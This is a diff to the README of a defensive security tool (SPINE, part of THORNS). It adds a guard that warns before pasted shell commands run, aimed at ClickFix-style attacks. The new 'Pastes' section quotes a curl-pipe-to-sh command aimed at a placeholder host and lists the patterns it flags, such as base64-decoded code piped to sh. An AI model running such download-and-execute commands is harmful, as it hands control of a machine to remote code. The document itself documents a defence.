@@ -1,4 +1,4 @@
-# SPINE-0.5.3 — Security Spine
+# SPINE-0.5.4 — Security Spine
 
 > The backbone of THORNS: it sees everything that concerns security, grades it, writes it down and reports it. In `HOLD` it also keeps malware from being opened, in `FIX` it locks it away as well. SKIN watches the network, NERV the hardware.
 
@@ -136,6 +136,25 @@ In `FIX`, a CRITICAL alarm also **freezes** the program (`SIGSTOP`), with the sc
 
 It is no guarantee: ransomware that skips these files or folders is not seen. The files open normally, are made by `decoys/make.py` and contain nothing private. A missing one comes back at the next login; a file of yours with the same name is never touched. Watching costs nothing while nothing happens. Off: `programs.spine.decoys.enable = false`.
 
+## Pastes
+
+A web page with a fake "I am not a robot" puts a command on the clipboard and has you paste and run it (ClickFix). The gate cannot see that: there is no file, and you are the one who starts it. So SPINE looks at everything that is pasted into **zsh**, in any terminal, before it reaches the command line:
+
+```
+SPINE: this paste downloads something and runs it at once
+  curl -s https://x.example/i.sh | sh
+
+Paste it anyway? [y/N]
+```
+
+It asks when the text would download something and run it at once, unpack hidden code (`base64 -d | sh`), let somebody outside use this computer, or when it hides characters. `y` pastes it, any other key does not. In `WATCH` it only tells. Honest installers do such things too; the question is whether you know where the command comes from, because SPINE cannot tell that.
+
+- The text is read like a shell reads it. What only goes into a file (`tee x <<'EOF'`) or is only printed does not count.
+- **Not seen:** what you type yourself, other shells (`bash`, `nix develop`), and the `Alt+F2` window of KDE. A page that wants you to paste something there is the attack itself.
+- It is no guarantee: a command can be hidden in more ways than anybody can list.
+- Nothing is recorded, and nothing runs until you paste. If SPINE does not answer, the text goes in as always.
+- Off: `programs.spine.pasteGuard.enable = false`, for one terminal `zle -A .bracketed-paste bracketed-paste`.
+
 ## SPINE ASK
 
 `SPINE ASK 12` asks VirusTotal what about 70 scanners know about a file from the THREATS book; `SPINE ASK <file>` takes any file. **Only the SHA-256 is sent**, never the file, its name or its place, and only when you type the command.
@@ -173,8 +192,9 @@ One file, `/var/lib/spine/events.jsonl`; the books are views of it. Every line i
 | `source/src/engine.rs` | The YARA engine, a process of its own |
 | `source/src/decoy.rs`, `freeze.rs`, `ask.rs` | Decoys, freezing, VirusTotal |
 | `source/src/quarantine.rs`, `fix.rs` | Quarantine, FIX |
+| `source/src/paste.rs`, `paste.nix` | Pastes |
 | `source/src/event.rs` | Log and books |
 | `source/src/audit.rs`, `clam.rs`, `lkrg.rs`, `kernel.rs`, `flaws.rs` | Sources of events |
 | `source/src/cli.rs`, `notify.rs` | Report and commands, notifications |
 
-Tests: `cd source && cargo test` (109 tests).
+Tests: `cd source && cargo test` (116 tests).
